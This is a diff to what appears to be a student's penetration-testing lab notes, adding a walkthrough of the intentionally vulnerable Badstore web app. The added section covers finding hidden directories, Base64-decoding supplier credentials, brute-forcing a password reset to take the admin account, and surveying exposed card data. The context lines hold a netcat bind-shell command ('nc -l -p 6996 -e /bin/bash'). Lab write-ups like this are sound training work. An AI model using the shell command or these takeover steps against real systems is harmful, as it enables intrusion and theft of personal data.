@@ -189,6 +189,72 @@ nc -l -p 6996 -e /bin/bash
 nc 192.168.1.83 6996
 ```
 ## Badstore
+### Robots.txt
+* In the BurpSuite scan I went to (Target/SiteMap/Badstore) and found a directory called /robots.txt.
+* I decided to check this out and went to this page (ex. 192.168.1.31/robots.txt).
+* On this page were links to other directories including (/upload, /supplier, /cgi-bin, /backup, and /scanbot).
+### Supplier and Accounts
+* I browsed to 192.168.1.31/supplier which led to another page /accounts. (192.168.1.31/supplier/accounts)
+* The information on this page seemed to be usernames and passwords as listed below. They also seem to be encrypted.
+```
+1001:am9ldXNlci9wYXNzd29yZC9wbGF0bnVtLzE5Mi4xNjguMTAwLjU2DQo=
+1002:a3JvZW1lci9zM0NyM3QvZ29sZC8xMC4xMDAuMTAwLjE=
+1003:amFuZXVzZXIvd2FpdGluZzRGcmlkYXkvMTcyLjIyLjEyLjE5
+1004:a2Jvb2tvdXQvc2VuZG1lYXBvLzEwLjEwMC4xMDAuMjA=
+```
+* After a quick google they seemed to be encrypted with Base64
+* Results of decryption below
+```
+joeuser/password/platnum/192.168.100.56
+kroemer/s3Cr3t/gold/10.100.100.1
+janeuser/waiting4Friday/172.22.12.19
+kbookout/sendmeapo/10.100.100.20
+```
+* We now have supplier credentials and IPs
+### Resetting Password
+* You can reset the password for any account and all you need is the username and security color. There are only a few colors to choose from so basically you can trial and error until the password gets reset. The passwords get reset to "Welcome".
+* I reset the "admin" password so now the admin credentials are "admin":"welcome"
+### Admin Account
+* After logging in with the Admin credentials I can now access a lot more
+* By going to (192.168.1.31/cgi-bin/badstore.cgi?action=admin) I have a few options. This includes:
+```
+View sales reports
+Reset user password
+Add user
+Delete user
+Show current users
+Troubleshooting
+Backup databases
+```
+### Sales Reports
+* Information included is:
+```
+Date
+Time
+Cost
+Count
+Items
+Account
+IP
+Credit card number
+Expiration date
+```
+### Reset Password Tab
+* This tab can reset any users password including its own. The good thing about this tab is that you can see all the usernames and it basically gives you access to all the accounts.
+### Add and Delete User
+* This tab is pretty self-explanatory. Add or delete users...
+### Show Current Users
+* This tab gives you all the usernames, encrypted passwords, password hints, full names, and roles.
+* We now have access to all accounts
+### Troubleshooting
+* This tab gives us a lot of information about the server. (Some info is important)
+```
+Server: Apache/1.3.28 (unix) mod_ssl/2.8.15 OpenSSL/0.9.7c
+Remote Port: 43640
+Root Document Path: /usr/local/apache/htdocs
+```
+### Backup Databases
+* This button allows us to backup the user information and order data to 192.168.1.31/backup giving us access to this data without having admin access.
 
 ## DVWA:
 
